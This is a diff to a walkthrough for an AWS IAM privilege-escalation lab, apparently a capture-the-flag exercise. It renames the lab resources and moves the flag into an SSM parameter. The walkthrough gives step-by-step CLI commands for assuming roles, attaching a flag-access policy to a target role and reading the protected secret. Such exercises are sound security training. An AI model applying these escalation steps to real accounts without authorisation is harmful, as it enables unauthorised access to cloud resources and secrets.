@@ -22,7 +22,7 @@ Assume the lab entry role using the role ARN provided by the lab deployment:
 
 ```bash
 # Replace with your specific role ARN from the deployment output
-ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/specter-lab-attachrolepolicy-entry"
+ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/aws-lab-attachrolepolicy-entry"
 
 # Assume the role and get temporary credentials
 CREDS=$(aws sts assume-role --role-arn "$ROLE_ARN" --role-session-name lab-session --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text)
@@ -45,7 +45,7 @@ Expected output:
 {
   "UserId": "AROA...:lab-session",
   "Account": "123456789012",
-  "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-attachrolepolicy-entry/lab-session"
+  "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-attachrolepolicy-entry/lab-session"
 }
 ```
 
@@ -66,7 +66,7 @@ echo "Current role: $ROLE_NAME"
 aws iam list-role-policies --role-name $ROLE_NAME | jq
 
 # Get the policy document
-aws iam get-role-policy --role-name $ROLE_NAME --policy-name specter-lab-attachrolepolicy-entry-policy | jq
+aws iam get-role-policy --role-name $ROLE_NAME --policy-name aws-lab-attachrolepolicy-entry-policy | jq
 ```
 
 You should see you have:
@@ -86,13 +86,13 @@ aws iam list-roles --query 'Roles[*].[RoleName,Description]' --output table
 
 Look for the target role:
 ```
-specter-lab-attachrolepolicy-target
+aws-lab-attachrolepolicy-target
 ```
 
 Get details about the target role:
 
 ```bash
-TARGET_ROLE="specter-lab-attachrolepolicy-target"
+TARGET_ROLE="aws-lab-attachrolepolicy-target"
 
 aws iam get-role --role-name $TARGET_ROLE | jq
 ```
@@ -106,7 +106,7 @@ Check the role's trust policy:
     "Statement": [{
       "Effect": "Allow",
       "Principal": {
-        "AWS": "arn:aws:iam::123456789012:role/specter-lab-attachrolepolicy-entry"
+        "AWS": "arn:aws:iam::123456789012:role/aws-lab-attachrolepolicy-entry"
       },
       "Action": "sts:AssumeRole"
     }]
@@ -128,7 +128,7 @@ aws iam list-attached-role-policies --role-name $TARGET_ROLE | jq
 aws iam list-role-policies --role-name $TARGET_ROLE | jq
 
 # Get inline policy details
-aws iam get-role-policy --role-name $TARGET_ROLE --policy-name specter-lab-attachrolepolicy-initial | jq
+aws iam get-role-policy --role-name $TARGET_ROLE --policy-name aws-lab-attachrolepolicy-initial | jq
 ```
 
 The role currently has minimal permissions (just `iam:ListAttachedRolePolicies` and `iam:ListRolePolicies` on itself).
@@ -149,12 +149,12 @@ export AWS_SECRET_ACCESS_KEY=$(cat /tmp/role-creds.json | jq -r '.Credentials.Se
 export AWS_SESSION_TOKEN=$(cat /tmp/role-creds.json | jq -r '.Credentials.SessionToken')
 
 # Try to access the flag
-aws iam get-role --role-name specter-lab-attachrolepolicy-flag-holder --query 'Role.Tags[?Key==`flag`].Value' --output text
+aws ssm get-parameter --name /aws-labs/aws-lab/attachrolepolicy/flag --with-decryption --query 'Parameter.Value' --output text
 ```
 
 Expected error:
 ```
-An error occurred (AccessDenied) when calling the GetRole operation
+An error occurred (AccessDenied) when calling the GetParameter operation
 ```
 
 This confirms the role doesn't currently have access to the flag.
@@ -185,13 +185,13 @@ aws iam list-policies --scope Local --query 'Policies[*].[PolicyName,Arn,Descrip
 
 Look for policies that might grant flag access. You should see:
 ```
-specter-lab-attachrolepolicy-flag-access
+aws-lab-attachrolepolicy-flag-access
 ```
 
 Get details about this policy:
 
 ```bash
-FLAG_POLICY_ARN=$(aws iam list-policies --scope Local --query 'Policies[?PolicyName==`specter-lab-attachrolepolicy-flag-access`].Arn' --output text)
+FLAG_POLICY_ARN=$(aws iam list-policies --scope Local --query 'Policies[?PolicyName==`aws-lab-attachrolepolicy-flag-access`].Arn' --output text)
 
 echo "Flag Access Policy ARN: $FLAG_POLICY_ARN"
 
@@ -202,7 +202,7 @@ POLICY_VERSION=$(aws iam get-policy --policy-arn $FLAG_POLICY_ARN --query 'Polic
 aws iam get-policy-version --policy-arn $FLAG_POLICY_ARN --version-id $POLICY_VERSION | jq
 ```
 
-**Key Finding**: This policy grants `iam:GetRole` and `iam:ListRoleTags` permissions on all resources!
+**Key Finding**: This policy grants `ssm:GetParameter` and `kms:Decrypt` for the lab flag!
 
 ### Step 8: Attach the Policy to the Target Role
 
@@ -246,7 +246,7 @@ Expected output:
 {
   "UserId": "AROA...:escalated-session",
   "Account": "123456789012",
-  "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-attachrolepolicy-target/escalated-session"
+  "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-attachrolepolicy-target/escalated-session"
 }
 ```
 
@@ -257,7 +257,7 @@ Expected output:
 Now with the elevated privileges from the attached policy, retrieve the flag:
 
 ```bash
-aws iam get-role --role-name specter-lab-attachrolepolicy-flag-holder --query 'Role.Tags[?Key==`flag`].Value' --output text
+aws ssm get-parameter --name /aws-labs/aws-lab/attachrolepolicy/flag --with-decryption --query 'Parameter.Value' --output text
 ```
 
 Expected output:
@@ -287,7 +287,7 @@ Target Role (updated with flag access policy)
     |
 Assumed Role (elevated permissions)
     |
-    | iam:GetRole on flag holder
+    | ssm:GetParameter on lab flag
     |
 Flag Retrieved!
 ```
